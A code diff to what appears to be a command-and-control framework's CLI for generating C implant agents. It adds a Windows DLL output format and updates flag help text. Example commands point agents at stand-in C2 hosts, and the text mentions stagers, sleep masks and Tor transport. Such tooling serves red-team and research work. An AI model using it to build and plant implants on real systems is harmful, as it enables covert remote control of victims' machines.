@@ -43,12 +43,15 @@ core/c_agent/src/transport/transport_<name>.c. Tor is shipped as the reference:
 The shellcode format is marked stager-run so stager_linux can bind its sleep
 mask; other formats stay standalone.
 
-Windows builds a hosted PE executable only. --type, --dynload,
---glibc-version and --rvvm are Linux-only and are ignored for Windows.
+Windows builds a hosted PE executable or a DLL exporting Run. The DLL entry
+blocks for the life of the agent, so the loader must call it on its own thread.
+--type, --dynload, --glibc-version and --rvvm are Linux-only and are ignored
+for Windows.
 
 Examples:
   generate_c --cc c2.example.com --type glibc --arch amd64
   generate_c --cc c2.example.com --platform windows --arch amd64
+  generate_c --cc c2.example.com --platform windows --arch amd64 --format dll
   generate_c --cc https://front.example.com --type glibc --arch amd64 --transport libssl
   generate_c --cc https://c2.example.com:8443 --type glibc --arch amd64 --transport libcurl
   generate_c --cc c2.example.com --interval 60 --jitter 50
@@ -57,7 +60,7 @@ Examples:
 		Run: CmdGenerateCAgent,
 	}
 
-	cmd.Flags().String("platform", builder.CAgentPlatforms[0], fmt.Sprintf("Target platform, available: %v (Windows is a hosted exe only)", builder.CAgentPlatforms))
+	cmd.Flags().String("platform", builder.CAgentPlatforms[0], fmt.Sprintf("Target platform, available: %v (Windows supports exe and dll)", builder.CAgentPlatforms))
 	cmd.Flags().StringP("type", "t", builder.CAgentLibcs[0], fmt.Sprintf("Linux C library variant, available: %v", builder.CAgentLibcs))
 	cmd.Flags().StringP("arch", "a", builder.CAgentArches[0], fmt.Sprintf("Target architecture, available: %v", builder.CAgentArches))
 	cmd.Flags().String("cc", defaultC2Address(), "C2 hostname, or an explicit http(s) URL for TLS (Required)")
@@ -68,7 +71,7 @@ Examples:
 	cmd.Flags().StringSlice("transport-option", nil, "Custom transport option as key=value (repeatable)")
 
 	cmd.Flags().String("crypto", builder.CAgentCryptoProviders[0], fmt.Sprintf("Crypto provider. Available: %v", builder.CAgentCryptoProviders))
-	cmd.Flags().String("format", builder.CAgentFormats[0], fmt.Sprintf("Output format, available: %v (Windows supports only exe)", builder.CAgentFormats))
+	cmd.Flags().String("format", builder.CAgentFormats[0], fmt.Sprintf("Output format, available: %v (Windows supports exe and dll)", builder.CAgentFormats))
 	cmd.Flags().String("gzip", builder.CAgentGzipProviders[0], fmt.Sprintf("Compression provider. Available: %v", builder.CAgentGzipProviders))
 	cmd.Flags().String("transport", builder.CAgentTransportProviders[0], fmt.Sprintf("Transport provider, available: %v (Windows supports http_raw and libcurl)", builder.CAgentTransportProviders))
 	cmd.Flags().String("dynload", builder.CAgentDynloadModes[0], fmt.Sprintf("Linux libc dynamic-loader symbols, available: %v", builder.CAgentDynloadModes))
